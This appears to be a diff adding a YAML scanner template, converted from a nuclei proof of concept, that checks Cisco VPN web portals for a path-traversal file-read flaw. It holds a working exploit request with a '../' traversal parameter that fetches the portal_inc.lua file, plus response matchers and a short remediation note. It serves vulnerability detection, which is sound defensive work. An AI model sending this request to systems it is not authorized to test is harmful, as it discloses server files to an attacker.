@@ -1,0 +1,90 @@
+Id:
+VulnIde: 'vuln-Tss-13280'
+Name: '思科vpn文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/+CSCOT+/translation-table?type=mst&textdomain=/%2bCSCOE%2b/portal_inc.lua&default-language&lang=../'
+    Headers: |-
+      Cookie: webvpnlogin=1; webvpnLang=en
+      Cache-Control: max-age=0
+      Sec-Ch-Ua: ".Not/A)Brand";v="99", "Google Chrome";v="103", "Chromium";v="103"
+      Sec-Ch-Ua-Mobile: ?0
+      Sec-Ch-Ua-Platform: "macOS"
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Sec-Fetch-Site: none
+      Sec-Fetch-Mode: navigate
+      Sec-Fetch-User: ?1
+      Sec-Fetch-Dest: document
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,zh-TW;q=0.8,en-US;q=0.7,en;q=0.6
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      socket_url_parse
+      LOAD_URL_LIST
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_all
+    Content: |-
+      application/octet-stream
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】思科vpn文件读取漏洞
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25976），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,i,s,c,o,,,f,i
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-25976）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=125976
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 思科vpn文件读取漏洞
+    Description: |
+      【语料描述】思科vpn文件读取漏洞
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25976），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,i,s,c,o,,,f,i
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-25976）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-25976)
+    Description: |
+      [Corpus] 思科vpn文件读取漏洞 (xsssql aid-25976). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: c,i,s,c,o,,,f,i.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
